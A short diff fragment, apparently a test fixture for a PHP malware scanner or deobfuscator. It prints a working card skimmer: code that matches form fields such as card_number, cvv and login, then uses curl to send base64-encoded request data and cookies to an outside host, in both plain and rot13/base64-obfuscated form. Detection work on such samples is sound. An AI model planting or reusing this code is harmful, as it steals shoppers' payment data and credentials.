@@ -2899,7 +2899,7 @@ $ACGHTK = "serialize";
 $jct = "preg_match";
 $isaZ = "shell_exec";
 if (preg_match("/shipping|year|securetrading|cvv|payment|dummy|card_number|firstname|cc_|cc_number|login|expiry|month|cvc2|billing|username/i", serialize($_REQUEST))) {
-    $bRtXPB = @shell_exec("curl  --data \"version=1&encode=" . base64_encode(serialize($_REQUEST) . "--" . serialize($_COOKIE)) . "&host=" . $_SERVER["HTTP_HOST"] . "\" " . "http://101request.com/testServer.php" . "> /dev/null 2>&1 &");
+    $bRtXPB = @shell_exec("curl  --data \"version=1&encode=" . base64_encode(serialize($_REQUEST) . "--" . serialize($_COOKIE)) . "&host=" . $_SERVER["HTTP_HOST"] . "\" http://101request.com/testServer.php> /dev/null 2>&1 &");
 }
 INPUT
 if (preg_match("/".base64_decode('c2VjdXJldHJhZGluZ3xtb250aHxkdW1teXx5ZWFyfGZpcnN0bmFtZXxjdmMyfGNjX251bWJlcnxsb2dpbnxjdnZ8YmlsbGluZ3x1c2VybmFtZXxjY198c2hpcHBpbmd8ZXhwaXJ5fHBheW1lbnR8Y2FyZF9udW1iZXI=')."/i", serialize($_POST))){ $bb = str_rot13('onfr64_rapbqr'); $dd=str_rot13('onfr64_qrpbqr'); //$ch = curl_init();
